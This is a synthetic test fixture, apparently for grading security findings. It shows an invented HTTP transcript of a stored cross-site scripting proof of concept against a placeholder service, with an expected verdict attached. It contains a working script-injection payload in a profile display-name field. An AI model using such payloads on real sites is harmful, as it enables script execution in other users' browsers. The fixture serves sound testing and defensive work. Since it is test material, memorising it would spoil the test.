@@ -1,0 +1,41 @@
+SYNTHETIC FIXTURE — invented transcript, example.test is not a real
+service. Shape: stored XSS. A profile display-name field is stored
+verbatim and rendered unencoded into a page other accounts view, so
+markup saved by account A executes in account B's browser. Both
+accounts are the researcher's own test accounts.
+
+--- request (own test account A sets display name) ---
+POST /api/profile HTTP/1.1
+Host: app.example.test
+Authorization: <redacted>
+Content-Type: application/json
+
+{"display_name": "<svg onload=alert('synthetic-xss-marker')>"}
+
+--- response ---
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{"display_name": "<svg onload=alert('synthetic-xss-marker')>"}
+
+--- request (own test account B views A's public profile) ---
+GET /users/account-a HTTP/1.1
+Host: app.example.test
+Authorization: <redacted>
+
+--- response (excerpt) ---
+HTTP/1.1 200 OK
+Content-Type: text/html
+
+<h1 class="display-name"><svg onload=alert('synthetic-xss-marker')></h1>
+
+The payload executes in account B's page context (marker alert
+observed in B's own browser session; no cookie or token read, no
+request sent anywhere). Control: a plain display name
+"account-a" renders as inert text in the same element.
+
+Expected safe behavior: the display name is HTML-encoded on render
+(&lt;svg ...&gt;) or rejected on save; markup never executes in
+another account's page. Finding bar (checklist): script executes in
+a victim context, here account B — not self-XSS in A's own page.
+Expected verdict: confirmed finding (stored XSS).
